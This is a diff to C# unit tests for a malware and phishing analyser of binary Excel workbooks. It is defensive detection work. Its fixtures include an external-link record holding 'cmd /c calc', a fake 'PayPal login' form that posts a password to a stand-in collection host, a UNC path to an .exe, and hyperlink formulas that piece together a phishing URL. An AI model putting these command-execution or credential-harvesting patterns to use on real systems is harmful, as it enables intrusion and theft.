@@ -126,12 +126,16 @@ public sealed class WorkbookTextTests
 
     private static byte[] PackedFormula(params byte[][] steps) => PackedRecord(8, [new byte[8], Wide("Open"), new byte[2], Four(steps.Sum(s => s.Length)), .. steps, new byte[4]]);
 
-    private static StaticArtifactAnalysisResult AnalyzePacked(string name, params byte[][] records)
+    private static byte[] PackedSteps => [.. Four(PackedText(Link).Length + 4), .. PackedText(Link), .. Call(Hyperlink, 1), .. new byte[4]];
+
+    private static StaticArtifactAnalysisResult AnalyzePacked(string name, params byte[][] records) => AnalyzeParts((name, [.. records.SelectMany(r => r)]));
+
+    private static StaticArtifactAnalysisResult AnalyzeParts(params (string Name, byte[] Content)[] parts)
     {
         using var file = new MemoryStream();
         using (var zip = new System.IO.Compression.ZipArchive(file, System.IO.Compression.ZipArchiveMode.Create, leaveOpen: true))
         {
-            foreach (var (part, content) in new (string, byte[])[] { ("[Content_Types].xml", [.. "<Types/>"u8]), (name, [.. records.SelectMany(r => r)]) })
+            foreach (var (part, content) in parts.Prepend(("[Content_Types].xml", [.. "<Types><Default Extension='bin' ContentType='application/vnd.ms-excel.sheet.binary.macroEnabled.main'/></Types>"u8])))
             {
                 using var entry = zip.CreateEntry(part).Open();
                 entry.Write(content);
@@ -149,6 +153,13 @@ public sealed class WorkbookTextTests
         { "xl/worksheets/sheet1.bin", [PackedRecord(129), PackedRecord(6, new byte[8], Wide(Link)), PackedRecord(66)] },
         { "xl/sharedStrings.bin", [PackedRecord(159, new byte[8]), PackedRecord(19, [0], Wide(Link)), PackedRecord(19, [0], Wide("Open"))] },
         { "xl/workbook.bin", [PackedRecord(131), PackedRecord(39, new byte[9], Wide("a"), Four(PackedText(Link).Length), PackedText(Link), new byte[4])] },
+        { "xl/worksheets/sheet1.bin", [PackedRecord(129), PackedRecord(427, new byte[16], PackedSteps)] },
+        { "xl/worksheets/sheet1.bin", [PackedRecord(129), PackedRecord(426, new byte[17], PackedSteps)] },
+        { "xl/worksheets/sheet1.bin", [PackedRecord(129), PackedRecord(8, new byte[8], Wide("Open"), new byte[2], Four(15), [0x60], new byte[14], Four(100), Four(1), Four(1), [1], Two(Link.Length), Encoding.Unicode.GetBytes(Link))] },
+        { "xl/worksheets/sheet1.bin", [PackedRecord(129), PackedRecord(463, new byte[42], PackedText("https://sign-"), PackedText("in.example/a"), Join)] },
+        { "xl/worksheets/sheet1.bin", [PackedRecord(37, [1, 2, 3]), PackedRecord(38), PackedRecord(129), PackedRecord(6, new byte[8], Wide(Link))] },
+        { "xl/sharedStrings.bin", [PackedRecord(159, new byte[8]), PackedRecord(19, [2], Wide(Link), Wide(new string('x', 7_000)), new byte[8])] },
+        { "xl/connections.bin", [PackedRecord(429, [1, 0, 0, 0]), PackedRecord(201, new byte[7], Wide(Link))] },
         { "xl/comments1.bin", [PackedRecord(628), PackedRecord(637, [0], Wide($"See {Link} today"))] }
     };
 
@@ -171,10 +182,46 @@ public sealed class WorkbookTextTests
         var hidden = AnalyzePacked(sheet, PackedRecord(129), PackedFormula(PackedText("https://sign-"), cell, Join, Call(Hyperlink, 1)));
         var damaged = AnalyzePacked(sheet, PackedRecord(129), PackedFormula(PackedText(Link))[..^9]);
 
-        Assert.All([hidden, damaged], r => Assert.Equal(ThreatVerdict.Unknown, r.Verdict));
-        Assert.Empty(hidden.CarvedIocs);
+        // A column of a table, and a function whose name is somewhere else
+        byte[] column = [0x18, 0x19, .. new byte[12]];
+        var table = AnalyzePacked(sheet, PackedRecord(129), PackedFormula(PackedText("https://sign-"), column, Join, Call(Hyperlink, 1)));
+        var newer = AnalyzePacked(sheet, PackedRecord(129), PackedFormula([0x23, 1, 0, 0, 0], PackedText("https://sign-"), PackedText("in.example/a"), Call(255, 3), Call(Hyperlink, 1)));
+        var share = AnalyzePacked(sheet, PackedRecord(129), PackedFormula(PackedText(@"\\files.example\share\a.exe"), Call(Hyperlink, 1)));
+        var cutOff = AnalyzePacked(sheet, PackedRecord(129), PackedRecord(6, new byte[8], Wide(Link)), [0]);
+
+        Assert.All([hidden, damaged, table, newer, share, cutOff], r => Assert.Equal(ThreatVerdict.Unknown, r.Verdict));
+        Assert.All([hidden, table, newer], r => Assert.DoesNotContain(r.CarvedIocs, i => i.Type == IocType.Url));
+        Assert.Contains(cutOff.CarvedIocs, i => i.Value == Link);
         Assert.Contains(AnalyzePacked("xl/externalLinks/externalLink1.bin", PackedRecord(360, [1, 0], Wide("cmd"), Wide("/c calc"))).MatchedRules, r => r.RuleId == "NL-YARA-020");
         Assert.Equal(ThreatVerdict.Benign, AnalyzePacked(sheet, PackedRecord(129), PackedRecord(6, new byte[8], Wide("Hello Tom"))).Verdict);
+    }
+
+    /// <summary>The first bytes of a sheet do not turn a page into a part that nobody opens.</summary>
+    [Theory]
+    [InlineData("invoice.html")]
+    [InlineData("invoice.xhtml")]
+    [InlineData("invoice.eml")]
+    public void PageThatBeginsLikeASheet_IsStillAnalysed(string name)
+    {
+        var page = Encoding.ASCII.GetBytes("<html><title>PayPal login</title><form action='https://collect.sign-in.example.net/p'><input type=password></form></html>");
+
+        Assert.NotEmpty(AnalyzeParts((name, PackedRecord(129, page))).Attachments ?? []);
+    }
+
+    /// <summary>What a printer needs is in a part of the same kind, which is not damaged because of that.</summary>
+    [Fact]
+    public void SettingsOfAPrinter_AreNoDamage() =>
+        Assert.Equal(ThreatVerdict.Benign, AnalyzeParts(("xl/worksheets/sheet1.bin", PackedRecord(129)), ("xl/printerSettings/printerSettings1.bin", [.. Encoding.Unicode.GetBytes("Printer 1"), 0xFF, 0xFF, 0xFF, 0xFF])).Verdict);
+
+    /// <summary>One byte of a formula can need hundreds of bytes of memory, and a megabyte of them fits into a small file.</summary>
+    [Fact]
+    public void FormulaThatIsTooLong_IsNotRead()
+    {
+        var before = GC.GetAllocatedBytesForCurrentThread();
+        var workbook = WorkbookText.ReadPacked([.. PackedRecord(129), .. PackedFormula(Enumerable.Repeat((byte)0x16, 8_000_000).ToArray())], new StringBuilder());
+
+        Assert.True(workbook.IsDamaged);
+        Assert.InRange(GC.GetAllocatedBytesForCurrentThread() - before, 0, 400_000_000);
     }
 
     [Fact]
@@ -182,7 +229,7 @@ public sealed class WorkbookTextTests
     {
         var elapsed = TimeLimit.Start();
         var random = new Random(1);
-        int[] types = [6, 8, 9, 10, 11, 19, 39, 360, 637];
+        int[] types = [6, 8, 9, 10, 11, 19, 39, 62, 360, 426, 427, 463, 637];
         for (var i = 0; i < 30_000; i++)
         {
             var noise = new byte[random.Next(0, 90)];
